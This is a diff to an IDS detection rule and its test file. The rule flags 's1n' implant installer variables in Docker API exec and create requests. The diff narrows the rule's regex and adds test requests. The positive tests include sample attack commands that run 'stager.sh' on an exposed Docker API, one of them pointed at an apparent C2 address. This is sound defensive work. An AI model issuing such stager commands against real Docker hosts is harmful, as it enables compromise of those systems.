@@ -1,5 +1,5 @@
 name: CYFAR MALWARE s1n installer variable in Docker API request
-rule: alert http any any -> $HOME_NET any (msg:"CYFAR MALWARE s1n installer variable in Docker API request"; flow:established,to_server; http.method; pcre:"/^(?:POST|PUT)$/"; http.uri; pcre:"/\/(?:v[0-9.]+\/)?(?:containers\/(?:create|[^\/?]+\/(?:exec|archive))|build|images\/create)(?:[?\/]|$)/i"; http.request_body; content:"C2_"; fast_pattern; pcre:"/(?<![A-Za-z0-9])C2_(?:UNIT|DIR|AGENT_ID|TTL_DAYS|ORPHAN_DAYS|NO_DEADMAN)(?:=|\\u003d)/"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/four-ways-to-stage-one-implant-s1n-1-5-against-an-exposed-docker-api.md; classtype:trojan-activity; sid:1000129007; rev:1; metadata:created_at 2026_12_13, updated_at 2026_12_13;)
+rule: alert http any any -> $HOME_NET any (msg:"CYFAR MALWARE s1n installer variable in Docker API request"; flow:established,to_server; http.method; pcre:"/^(?:POST|PUT)$/"; http.uri; pcre:"/\/(?:v[0-9.]+\/)?(?:containers\/(?:create|[^\/?]+\/(?:exec|archive))|build|images\/create)(?:[?\/]|$)/i"; http.request_body; content:"C2_"; fast_pattern; pcre:"/(?<![A-Za-z0-9_])C2_(?:UNIT|DIR|AGENT_ID|TTL_DAYS|ORPHAN_DAYS|NO_DEADMAN)(?:=|\\u003d)/"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/four-ways-to-stage-one-implant-s1n-1-5-against-an-exposed-docker-api.md; classtype:trojan-activity; sid:1000129007; rev:2; metadata:created_at 2026_12_13, updated_at 2026_12_13;)
 tests:
 - name: 'positive exec: stager.sh run with C2_UNIT / C2_NO_DEADMAN overrides'
   expected_sids:
@@ -492,3 +492,61 @@ tests:
     - 474554202f636f6e7461696e6572732f633066666565303030303030303030303030303030303030303030303030303030303030303030303030303030303030303030303030303030303030303030312f6c6f67733f7374646f75743d31267461696c3d3520485454502f312e310d0a486f73743a2031302e302e302e323a323337350d0a557365722d4167656e743a206375726c2f382e31342e310d0a4163636570743a202a2f2a0d0a0d0a
     server_response: "HTTP/1.1 200 OK\r\nContent-Type: text/plain\r\nContent-Length: 33\r\n\r\nREAL EGRESS-REAL-87K-20261107-Zq7"
     decoded_head: 'GET /containers/c0ffee0000000000000000000000000000000000000000000000000000000001/logs?stdout=1&tail=5 HTTP/1.1\r\nHost: 10.0.0.2:2375\r\nUser-Agent: curl/8.14.1\r\nAccept: */*\r\n\r\n'
+- name: 'positive exec: C2_DIR after a semicolon inside single quotes'
+  expected_sids:
+  - 1000129007
+  request:
+    method: POST
+    uri: /containers/c0ffee0000000000000000000000000000000000000000000000000000000001/exec
+    host: 10.0.0.2:2375
+    port: 2375
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    headers:
+      User-Agent: curl/8.14.1
+      Accept: '*/*'
+      Content-Type: application/json
+    body: '{"AttachStdout":true,"AttachStderr":true,"Cmd":["sh","-c","cd /tmp; export X=1;C2_DIR=/opt/x sh stager.sh 87.232.225.129:41443"]}'
+- name: 'positive exec: JSON-escaped equals sign after C2_TTL_DAYS'
+  expected_sids:
+  - 1000129007
+  request:
+    method: POST
+    uri: /containers/c0ffee0000000000000000000000000000000000000000000000000000000001/exec
+    host: 10.0.0.2:2375
+    port: 2375
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    headers:
+      User-Agent: curl/8.14.1
+      Accept: '*/*'
+      Content-Type: application/json
+    body: '{"AttachStdout":true,"AttachStderr":true,"Cmd":["sh","-c","\"C2_TTL_DAYS\u003d7\" sh stager.sh"]}'
+- name: 'negative exec: AWS_C2_TTL_DAYS is a prefixed variable name, not an installer override'
+  expected_sids: []
+  request:
+    method: POST
+    uri: /containers/c0ffee0000000000000000000000000000000000000000000000000000000001/exec
+    host: 10.0.0.2:2375
+    port: 2375
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    headers:
+      User-Agent: curl/8.14.1
+      Accept: '*/*'
+      Content-Type: application/json
+    body: '{"AttachStdout":true,"Cmd":["/bin/sh","-c","AWS_C2_TTL_DAYS=30 ./billing-job --run"]}'
+- name: 'negative exec: MY_C2_DIR and APP_C2_UNIT are prefixed variable names'
+  expected_sids: []
+  request:
+    method: POST
+    uri: /containers/c0ffee0000000000000000000000000000000000000000000000000000000001/exec
+    host: 10.0.0.2:2375
+    port: 2375
+    client_ip: 198.51.100.10
+    server_ip: 10.0.0.2
+    headers:
+      User-Agent: curl/8.14.1
+      Accept: '*/*'
+      Content-Type: application/json
+    body: '{"AttachStdout":true,"Cmd":["/bin/sh","-c","MY_C2_DIR=/opt APP_C2_UNIT=web ./deploy.sh"]}'
